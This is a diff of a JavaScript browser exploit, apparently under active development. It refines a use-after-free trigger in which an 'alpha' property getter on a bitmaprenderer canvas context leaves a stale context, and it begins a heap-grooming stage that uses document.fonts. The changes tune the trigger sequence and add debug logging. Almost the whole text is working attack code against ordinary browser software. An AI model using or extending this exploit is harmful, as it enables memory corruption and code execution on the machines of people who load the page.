@@ -54,10 +54,9 @@ function hex(x){ return '0x'+x.toString(16); }
 async function main(){
   bk('BOOT','u=' + navigator.userAgent.slice(0,52));
 
-  // ---- Stage 1: UAF trigger (p553 family: bitmaprenderer outer + alpha getter) ----
+  // ---- Stage 1: UAF trigger (p553 EXACT sequence — no pre-existing 2d context) ----
   var cvs = document.createElement('canvas'); cvs.width = 256; cvs.height = 256;
   document.body.appendChild(cvs);
-  cvs.getContext('2d').fillRect(0,0,8,8);
   var inner = null, armed = 0;
   var opts = {};
   Object.defineProperty(opts, 'alpha', { configurable: true, get: function(){
@@ -66,8 +65,8 @@ async function main(){
     return true;
   }});
   var outer = cvs.getContext('bitmaprenderer', opts);
-  if (!inner || inner === outer){ bk('FATAL','trigger failed'); bk('DONE','aborted'); return; }
-  bk('T1','desync OK — inner stale, canvas now bitmaprenderer');
+  if (!inner || inner === outer){ bk('FATAL','trigger failed armed=' + armed + ' inner=' + (!!inner) + ' same=' + (inner === outer)); bk('DONE','aborted'); return; }
+  bk('T1','desync OK — inner stale, canvas now bitmaprenderer (armed=' + armed + ')');
 
   // ---- Stage 2: face farm through the stale window (fontStateChanged client-walk arm) ----
   var set = document.fonts;
